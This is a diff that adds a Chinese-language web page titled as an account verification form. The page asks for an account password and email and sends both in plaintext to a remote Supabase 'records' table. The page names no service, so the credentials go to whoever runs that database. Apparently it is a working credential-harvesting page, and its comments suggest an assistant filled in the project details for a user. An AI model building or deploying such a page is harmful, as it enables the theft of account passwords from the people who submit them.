@@ -1,0 +1,347 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>账号认证提交</title>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+
+  html, body { height: 100%; }
+
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, "PingFang SC", "Hiragino Sans GB", "Microsoft YaHei", "Helvetica Neue", sans-serif;
+    background: #e0e0e0;
+    -webkit-font-smoothing: antialiased;
+    font-stretch: condensed;
+    color: #1a1a1a;
+  }
+
+  /* 手机白色面板：桌面端居中显示，两侧露出灰色背景，与截图一致 */
+  .page {
+    max-width: 422px;
+    margin: 0 auto;
+    min-height: 100vh;
+    background: #ffffff;
+    padding: 46px 28px 48px;
+  }
+
+  /* ===== 表单区 ===== */
+  .field { margin-bottom: 18px; }
+
+  .field label {
+    display: block;
+    font-size: 17px;
+    font-weight: 600;
+    line-height: 1.2;
+    color: #1c1c1c;
+    margin-bottom: 12px;
+    letter-spacing: 0.5px;
+    transform: scaleX(.86);
+    transform-origin: left center;
+  }
+
+  .field input {
+    width: 100%;
+    height: 42px;
+    padding: 0 15px;
+    font-size: 14.5px;
+    font-stretch: condensed;
+    color: #111;
+    background: #fff;
+    border: 1px solid #e6e6e6;
+    border-radius: 10px;
+    outline: none;
+    transition: border-color .15s ease, box-shadow .15s ease;
+  }
+
+  .field input::placeholder { color: #bbb; }
+
+  .field input:focus {
+    border-color: #21a969;
+    box-shadow: 0 0 0 3px rgba(33, 169, 105, .14);
+  }
+
+  .field input.invalid {
+    border-color: #e0524d;
+    box-shadow: 0 0 0 3px rgba(224, 82, 77, .12);
+  }
+
+  .submit-btn {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 9px;
+    width: 100%;
+    height: 53px;
+    border: none;
+    border-radius: 13px;
+    background: #21a969;
+    color: #fff;
+    cursor: pointer;
+    transition: transform .12s ease, background .2s ease, opacity .2s ease;
+  }
+
+  .btn-text {
+    display: inline-block;
+    font-size: 18px;
+    font-weight: 500;
+    letter-spacing: 4px;
+    text-indent: 4px; /* 抵消字间距，保证视觉居中 */
+    transform: scaleX(.86);
+    transform-origin: center center;
+  }
+
+  .btn-spinner {
+    width: 16px; height: 16px; flex: none;
+    border: 2px solid rgba(255, 255, 255, .35);
+    border-top-color: #fff;
+    border-radius: 50%;
+    animation: btn-spin .7s linear infinite;
+  }
+  .btn-spinner[hidden] { display: none; }
+  .btn-check { display: inline-flex; align-items: center; justify-content: center; flex: none; }
+  .btn-check[hidden] { display: none; }
+  .btn-check svg { width: 18px; height: 18px; }
+  @keyframes btn-spin { to { transform: rotate(360deg); } }
+
+  .submit-btn:active { transform: scale(.985); }
+  .submit-btn:disabled { cursor: default; }
+  .submit-btn.is-error { background: #dc2626; }
+
+  /* ===== 订单记录区 ===== */
+  .record-wrap[hidden] { display: none; }
+
+  .record-title {
+    margin: 44px 0 17px;
+    font-size: 20px;
+    font-weight: 700;
+    color: #111;
+    letter-spacing: 1px;
+    transform: scaleX(.86);
+    transform-origin: left center;
+  }
+
+  /* 截图中卡片比输入框略宽，向两侧外扩 */
+  .record-card {
+    margin: 0 -22px;
+    padding: 12px 30px;
+    background: #fff;
+    border: 1px solid #ededed;
+    border-radius: 16px;
+  }
+
+  .rec-line {
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    padding: 10px 0;
+    font-size: 15px;
+    line-height: 1.2;
+    border-bottom: 1px solid #ececec;
+  }
+
+  .rec-line .k {
+    color: #222;
+    font-weight: 500;
+    letter-spacing: .5px;
+    transform: scaleX(.86);
+    transform-origin: left center;
+  }
+
+  .rec-line .v {
+    color: #111;
+    font-weight: 600;
+    max-width: 62%;
+    text-align: right;
+    word-break: break-all;
+    transform: scaleX(.86);
+    transform-origin: right center;
+  }
+
+  /* ===== 小屏适配 ===== */
+  @media (max-width: 380px) {
+    .page { padding: 30px 22px 40px; }
+    .field { margin-bottom: 18px; }
+    .field label { font-size: 16px; margin-bottom: 11px; }
+    .field input { height: 42px; font-size: 14px; }
+    .submit-btn { height: 51px; }
+    .btn-text { font-size: 17px; }
+    .record-title { font-size: 19px; margin: 38px 0 15px; }
+    .record-card { margin: 0 -16px; padding: 10px 20px; }
+    .rec-line { font-size: 14px; padding: 9px 0; }
+  }
+</style>
+</head>
+<body>
+  <main class="page">
+    <form id="authForm" novalidate>
+      <div class="field">
+        <label for="password">密码</label>
+        <input id="password" type="text" autocomplete="off">
+      </div>
+
+      <div class="field">
+        <label for="email">账号邮箱</label>
+        <input id="email" type="text" autocomplete="off">
+      </div>
+
+      <button type="submit" class="submit-btn" id="submitBtn">
+        <span class="btn-spinner" id="btnSpinner" hidden></span>
+        <span class="btn-check" id="btnCheck" hidden>
+          <svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"/></svg>
+        </span>
+        <span class="btn-text" id="btnText">提交</span>
+      </button>
+    </form>
+
+    <div class="record-wrap" id="recordWrap" hidden>
+      <h2 class="record-title">订单记录</h2>
+
+      <section class="record-card">
+        <div class="rec-line">
+          <span class="k">密码</span>
+          <span class="v" id="recPwd">-</span>
+        </div>
+        <div class="rec-line">
+          <span class="k">邮箱</span>
+          <span class="v" id="recEmail">-</span>
+        </div>
+        <div class="rec-line">
+          <span class="k">时间</span>
+          <span class="v" id="recTime">-</span>
+        </div>
+      </section>
+    </div>
+  </main>
+
+  <script src="https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2"></script>
+  <script>
+    (function () {
+      // ===== Supabase 配置：把下面两个占位符替换为你项目的 URL 和 anon key =====
+      var SUPABASE_URL = 'https://fkerpglcsaiukcxxmvtu.supabase.co'; // 已按你的项目 ID 填好，若与控制台 Project URL 不一致请替换
+      var SUPABASE_ANON_KEY = 'sb_publishable_7lq0AJ448RD1TSE2uWzN5A_7CHbq4Kd'; // 可发布密钥（anon public key）
+
+      function supabaseReady() {
+        return !!(window.supabase &&
+          SUPABASE_URL.indexOf('你的项目地址') === -1 &&
+          SUPABASE_ANON_KEY.indexOf('你的 anon') === -1);
+      }
+      var sb = supabaseReady() ? window.supabase.createClient(SUPABASE_URL, SUPABASE_ANON_KEY) : null;
+
+      var form = document.getElementById('authForm');
+      var pwdInput = document.getElementById('password');
+      var emailInput = document.getElementById('email');
+      var submitBtn = document.getElementById('submitBtn');
+      var btnText = document.getElementById('btnText');
+      var btnSpinner = document.getElementById('btnSpinner');
+      var btnCheck = document.getElementById('btnCheck');
+      var btnResetTimer = null;
+      var recordWrap = document.getElementById('recordWrap');
+      var recPwd = document.getElementById('recPwd');
+      var recEmail = document.getElementById('recEmail');
+      var recTime = document.getElementById('recTime');
+
+      function pad(n) { return String(n).padStart(2, '0'); }
+
+      function nowText() {
+        var d = new Date();
+        return d.getFullYear() + '-' + pad(d.getMonth() + 1) + '-' + pad(d.getDate()) +
+          ' ' + pad(d.getHours()) + ':' + pad(d.getMinutes()) + ':' + pad(d.getSeconds());
+      }
+
+      // 输入时清除错误红框
+      [pwdInput, emailInput].forEach(function (el) {
+        el.addEventListener('input', function () { el.classList.remove('invalid'); });
+      });
+
+      // 按钮状态：idle 提交 / loading 连接后台服务器中 / success 连接成功 / error 失败
+      function setBtnState(state, msg) {
+        submitBtn.classList.remove('is-loading', 'is-success', 'is-error');
+        if (state === 'loading') {
+          submitBtn.disabled = true;
+          submitBtn.classList.add('is-loading');
+          btnSpinner.hidden = false;
+          btnCheck.hidden = true;
+          btnText.textContent = '连接后台服务器中…';
+        } else if (state === 'success') {
+          submitBtn.disabled = true;
+          submitBtn.classList.add('is-success');
+          btnSpinner.hidden = true;
+          btnCheck.hidden = false;
+          btnText.textContent = '连接成功';
+        } else if (state === 'error') {
+          submitBtn.disabled = true;
+          submitBtn.classList.add('is-error');
+          btnSpinner.hidden = true;
+          btnCheck.hidden = true;
+          btnText.textContent = msg || '连接失败，请重试';
+        } else {
+          submitBtn.disabled = false;
+          btnSpinner.hidden = true;
+          btnCheck.hidden = true;
+          btnText.textContent = '提交';
+        }
+      }
+
+      // 连接 Supabase 云端并插入一条提交记录（跨设备、跨距离均可接收）
+      function connectAndSubmit(payload) {
+        if (!sb) return Promise.reject(new Error('未配置 Supabase'));
+        return sb.from('records').insert({
+          password: payload.password,
+          email: payload.email
+        }).then(function (res) {
+          if (res.error) throw res.error;
+          return res;
+        });
+      }
+
+      form.addEventListener('submit', function (e) {
+        e.preventDefault();
+
+        var pwd = pwdInput.value.trim();
+        var email = emailInput.value.trim();
+        var valid = true;
+
+        pwdInput.classList.remove('invalid');
+        emailInput.classList.remove('invalid');
+
+        if (!pwd) { pwdInput.classList.add('invalid'); valid = false; }
+        if (!email) { emailInput.classList.add('invalid'); valid = false; }
+
+        if (!valid) {
+          (pwd ? emailInput : pwdInput).focus();
+          return;
+        }
+
+        clearTimeout(btnResetTimer);
+
+        if (!supabaseReady()) {
+          setBtnState('error', '请先配置 Supabase');
+          btnResetTimer = setTimeout(function () { setBtnState('idle'); }, 1800);
+          return;
+        }
+
+        setBtnState('loading');
+
+        connectAndSubmit({ password: pwd, email: email }).then(function () {
+          // 云端写入成功：在本页显示本次提交的订单记录
+          var timeText = nowText();
+          recordWrap.hidden = false;
+          recPwd.textContent = pwd;
+          recEmail.textContent = email;
+          recTime.textContent = timeText;
+          recordWrap.scrollIntoView({ behavior: 'smooth', block: 'nearest' });
+
+          setBtnState('success');
+          btnResetTimer = setTimeout(function () { setBtnState('idle'); }, 1400);
+        }).catch(function (err) {
+          console.error('提交失败', err);
+          setBtnState('error');
+          btnResetTimer = setTimeout(function () { setBtnState('idle'); }, 1800);
+        });
+      });
+    })();
+  </script>
+</body>
+</html>
